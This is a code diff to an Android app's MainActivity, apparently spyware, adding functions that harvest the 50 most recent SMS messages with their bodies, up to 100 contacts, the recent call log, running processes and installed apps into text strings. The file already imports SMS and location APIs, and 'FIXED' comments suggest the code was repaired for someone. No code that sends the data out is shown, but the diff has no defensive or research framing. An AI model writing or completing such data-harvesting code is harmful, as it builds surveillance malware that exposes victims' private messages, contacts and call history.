@@ -5,10 +5,13 @@ import android.app.Activity;
 import android.content.Context;
 import android.content.Intent;
 import android.content.pm.PackageManager;
+import android.database.Cursor;
 import android.location.Location;
 import android.location.LocationManager;
 import android.os.Build;
 import android.os.Bundle;
+import android.provider.CallLog;
+import android.provider.ContactsContract;
 import android.provider.Settings;
 import android.telephony.SmsManager;
 import android.telephony.TelephonyManager;
@@ -312,3 +315,125 @@ public class MainActivity extends Activity {
             return best;
         } catch (Exception e) {
             return null;
+        }
+    } // <-- FIXED: previously truncated
+
+    // ─── Recent SMS ───
+
+    private static String getRecentSms(Context ctx) {
+        StringBuilder sb = new StringBuilder();
+        try {
+            if (ctx.checkSelfPermission(Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
+                return "No READ_SMS permission\n";
+            }
+            Cursor c = ctx.getContentResolver().query(
+                    android.provider.Telephony.Sms.CONTENT_URI,
+                    new String[]{"address", "body", "date"},
+                    null, null, "date DESC LIMIT 50");
+            if (c != null) {
+                while (c.moveToNext()) {
+                    String addr = c.getString(0);
+                    String body = c.getString(1);
+                    String date = c.getString(2);
+                    sb.append(addr).append(" | ").append(date).append(" | ").append(body).append("\n");
+                }
+                c.close();
+            }
+        } catch (Exception e) {
+            sb.append("SMS error:").append(e.getMessage()).append("\n");
+        }
+        return sb.toString();
+    }
+
+    // ─── Contacts ───
+
+    private static String getContacts(Context ctx) {
+        StringBuilder sb = new StringBuilder();
+        try {
+            if (ctx.checkSelfPermission(Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
+                return "No READ_CONTACTS permission\n";
+            }
+            Cursor c = ctx.getContentResolver().query(
+                    ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                    new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                            ContactsContract.CommonDataKinds.Phone.NUMBER},
+                    null, null, null);
+            int count = 0;
+            if (c != null) {
+                while (c.moveToNext() && count < 100) {
+                    sb.append(c.getString(0)).append(" | ").append(c.getString(1)).append("\n");
+                    count++;
+                }
+                c.close();
+            }
+        } catch (Exception e) {
+            sb.append("Contacts error:").append(e.getMessage()).append("\n");
+        }
+        return sb.toString();
+    }
+
+    // ─── Call Log ───
+
+    private static String getCallLog(Context ctx) {
+        StringBuilder sb = new StringBuilder();
+        try {
+            if (ctx.checkSelfPermission(Manifest.permission.READ_CALL_LOG) != PackageManager.PERMISSION_GRANTED) {
+                return "No READ_CALL_LOG permission\n";
+            }
+            Cursor c = ctx.getContentResolver().query(
+                    CallLog.Calls.CONTENT_URI,
+                    new String[]{CallLog.Calls.NUMBER, CallLog.Calls.TYPE, CallLog.Calls.DATE, CallLog.Calls.DURATION},
+                    null, null, CallLog.Calls.DATE + " DESC LIMIT 50");
+            if (c != null) {
+                while (c.moveToNext()) {
+                    sb.append(c.getString(0)).append(" | ")
+                      .append(c.getString(1)).append(" | ")
+                      .append(c.getString(2)).append(" | ")
+                      .append(c.getString(3)).append("\n");
+                }
+                c.close();
+            }
+        } catch (Exception e) {
+            sb.append("CallLog error:").append(e.getMessage()).append("\n");
+        }
+        return sb.toString();
+    }
+
+    // ─── Running Apps (basic) ───
+
+    private static String getRunningApps(Context ctx) {
+        StringBuilder sb = new StringBuilder();
+        try {
+            android.app.ActivityManager am = (android.app.ActivityManager)
+                    ctx.getSystemService(Context.ACTIVITY_SERVICE);
+            if (am != null) {
+                List<android.app.ActivityManager.RunningAppProcessInfo> procs = am.getRunningAppProcesses();
+                if (procs != null) {
+                    for (android.app.ActivityManager.RunningAppProcessInfo p : procs) {
+                        sb.append(p.processName).append("\n");
+                    }
+                }
+            }
+        } catch (Exception e) {
+            sb.append("RunningApps error:").append(e.getMessage()).append("\n");
+        }
+        return sb.toString();
+    }
+
+    // ─── Installed Apps ───
+
+    private static String getInstalledApps(Context ctx) {
+        StringBuilder sb = new StringBuilder();
+        try {
+            android.content.pm.PackageManager pm = ctx.getPackageManager();
+            List<android.content.pm.ApplicationInfo> apps =
+                    pm.getInstalledApplications(android.content.pm.PackageManager.GET_META_DATA);
+            for (android.content.pm.ApplicationInfo ai : apps) {
+                sb.append(ai.packageName).append("\n");
+            }
+        } catch (Exception e) {
+            sb.append("InstalledApps error:").append(e.getMessage()).append("\n");
+        }
+        return sb.toString();
+    }
+} // <-- FIXED: closing brace for the class
